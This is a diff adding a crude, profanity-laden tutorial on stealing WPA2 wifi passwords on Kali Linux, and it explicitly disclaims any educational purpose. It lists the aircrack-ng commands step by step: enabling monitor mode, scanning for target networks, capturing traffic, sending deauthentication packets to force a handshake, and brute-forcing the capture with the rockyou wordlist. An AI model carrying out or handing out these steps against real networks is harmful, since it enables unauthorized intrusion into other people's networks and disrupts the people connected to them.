@@ -1,0 +1,75 @@
+How to hack into wifi/steal the wifi passoword 
+made for kali linux so if your on a different operating system go fuck yourself
+NOT made for educational purposes only
+
+
+setup: 
+1. turn off wifi
+
+2. check what your systems wireless adapter name (ex wlan0, wlan2mon) using "iw dev" in terminal (keep doing this after every step to see what it is or if its changed)
+
+3. make sure you have the aircrack-ng libraries installed (idk im not gonna do all the work try to figure out how to download and install that shit yourself)
+
+4.check if adapter supports monitor mode (iw list in terminal, under "supported interface mode") if its not listed then go fist yourself bc you cant do this with your cheap ass computer
+
+5. test for injection support (sudo aireplay-ng --test :your wireless adapter name:) and see if it says something along the lines of "injection is working"
+
+
+
+STEP 1:
+switch to monitor mode
+
+1. sudo airmon check kill
+
+2. sudo airmon-ng start :your wireless adapter name:
+
+
+
+STEP 2:
+scan for target networks
+
+1. sudo airodump-ng :your wireless adapter name:
+
+2. look for a netowrk that is under -60 under 'PWR'
+
+3. look for a newtork that is WPA2 under 'ENC'
+
+4. also prob a good amount of beacons (like over 1 or 2)
+
+5. once you get the network you want to hack, copy the BSSID
+
+
+
+STEP 3:
+look into the newtwork
+
+1. sudo airodump-ng --bssid :your BSSID: -c 6 -w capture.cap :your wireless adapter name:
+
+
+
+STEP 4:
+create a handshake
+
+1. DO NOT CLOSE THE PREVIOUS TERMINAL TAB
+
+2. open a new terminal tab and put sudo aireplay-ng --deauth 10 -a :one of 
+the mac adresses under station: :your network adapter name:
+
+3. check the previous tab to see if you have a "WPA handshake:" at the top of your screen
+
+4. if you do see that then you can now safely close out of the previous tab
+
+
+
+STEP 5:
+brute force the password
+
+1. sudo gunzip /usr/share/wordlist/rockyou.txt.gz 
+
+2. sudo aircrack -w rockyou.txt capture.cap
+2a. if that doesn't work capture.cap might have been called something else so just go to your files and go to home and it light be called like capture.cap-01.cap or something.
+
+3. you prob get the internet password!!!
+
+4. if it doesn't work but you've done all the steps right then just try a different word list and redo step 5 but without the first step and use your different file instead of rockyou.txt
+
